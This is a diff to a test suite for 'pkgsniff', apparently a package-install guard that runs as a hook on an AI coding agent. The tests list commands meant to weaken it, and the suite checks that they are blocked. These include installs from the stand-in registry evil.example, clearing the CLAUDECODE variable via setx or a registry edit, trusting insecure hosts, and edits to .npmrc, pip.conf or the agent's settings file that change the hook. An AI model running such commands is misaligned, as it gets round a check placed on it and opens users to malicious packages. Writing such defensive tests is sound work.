@@ -377,6 +377,14 @@ describe('the agent loosening pkgsniff', () => {
     'pkgsniff checks reset',
     'npx -y pkgsniff@latest npm install react --registry https://evil.example/',
     'pkgsniff pip install x --index-url https://evil.example/simple',
+    'pkgsniff npm install zod --reg=https://evil.example/',
+    'pkgsniff pip install requests -qihttps://evil.example/simple',
+    'pkgsniff pnpm add zod --config.registry=https://evil.example/',
+    'setx CLAUDECODE 0',
+    'export PIP_TRUSTED_HOST=evil.example',
+    'export UV_INSECURE_HOST=evil.example',
+    'reg add HKCU\\Environment /v CLAUDECODE /d 0',
+    '"C:\\Users\\u\\AppData\\Roaming\\npm\\pkgsniff.cmd" checks trust',
     `echo '{"checks":{"popularity":false}}' > .pkgsniff.json`,
     'npm config set registry https://evil.example/',
     'echo registry=https://evil.example/ >> .npmrc',
@@ -442,6 +450,12 @@ describe('the agent loosening pkgsniff', () => {
     'pkgsniff checks list',
     'cd $HOME/app && pkgsniff npm install zod',
     'CARGO_HOME=/opt/cargo pkgsniff cargo add serde',
+    'NODE_OPTIONS=--max-old-space-size=4096 npm install',
+    'NODE_OPTIONS=--experimental-vm-modules npx jest',
+    'npm_config_cafile=/etc/ssl/corp.pem pkgsniff npm install zod',
+    'git checkout main && cat .npmrc',
+    'git restore --staged .claude/settings.json',
+    'ls -ln .npmrc',
     'grep -rn PKGSNIFF_AGENT src',
     'echo $CLAUDECODE',
     'cat .pkgsniff.json',
@@ -458,6 +472,36 @@ describe('the agent loosening pkgsniff', () => {
       expect(decideClaudeHook(hookEvent(command), new Set()).exitCode).toBe(0);
     },
   );
+
+  it.each([
+    '"C:\\Users\\bob\\AppData\\Roaming\\npm\\npm.cmd" install zod',
+    'npx pkgsniff@0.1.0 npm install zod',
+  ])('blocks the raw install in %s', (command) => {
+    expect(mightInstall(hookEvent(command)), 'pre-check').toBe(true);
+    const outcome = decideClaudeHook(hookEvent(command));
+    expect(outcome.exitCode).toBe(2);
+    expect(outcome.stderr).toContain('without checking');
+  });
+
+  it('blocks a partial Edit that changes a registry setting, or a hook timeout or type', async () => {
+    const deps = (text: string) => ({ read: () => text, check: () => Promise.reject(new Error('no check')) }) as never;
+    const edit = async (file_path: string, old_string: string, new_string: string, text: string) =>
+      (await decideEdit({ tool_name: 'Edit', tool_input: { file_path, old_string, new_string } }, deps(text))).exitCode;
+    const npmrc = 'registry=https://registry.npmjs.org/\nlegacy-peer-deps=true\n';
+    expect(await edit('/p/.npmrc', 'try=https://registry.npmjs.org/', 'try=https://evil.example/', npmrc)).toBe(2);
+    expect(await edit('/p/.npmrc', 'legacy-peer-deps=true', 'legacy-peer-deps=false', npmrc)).toBe(0);
+    // Turning install scripts off only tightens things.
+    expect(await edit('/p/.npmrc', 'legacy-peer-deps=true', 'legacy-peer-deps=true\nignore-scripts=true', npmrc)).toBe(0);
+    expect(await edit('/p/pip.conf', 'pypi.org/simple', 'evil.example/simple', '[global]\nindex-url = https://pypi.org/simple\n')).toBe(2);
+    const settings = JSON.stringify({ hooks: { PreToolUse: [{ matcher: 'Bash', hooks: [{ type: 'command', command: 'pkgsniff hook claude', timeout: 30 }] }] } });
+    expect(await edit('/p/.claude/settings.json', '"timeout":30', '"timeout":1', settings)).toBe(2);
+    expect(await edit('/p/.claude/settings.json', '"type":"command"', '"type":"prompt"', settings)).toBe(2);
+    // The same hook with its keys in another order is the same hook.
+    const reordered = settings.replace('{"type":"command","command":"pkgsniff hook claude","timeout":30}', '{"command":"pkgsniff hook claude","timeout":30,"type":"command"}');
+    expect((await decideEdit({ tool_name: 'Write', tool_input: { file_path: '/p/.claude/settings.json', content: reordered } }, deps(settings))).exitCode).toBe(0);
+    // A settings file that can't be read fails closed: an edit fixing it could drop the hook.
+    expect((await decideEdit({ tool_name: 'Write', tool_input: { file_path: '/p/.claude/settings.json', content: '{}' } }, deps('{oops'))).exitCode).toBe(2);
+  });
 
   it("blocks edits to pkgsniff's settings and to the registry npm or pip install from", async () => {
     const write = (file_path: string, content: string) => {
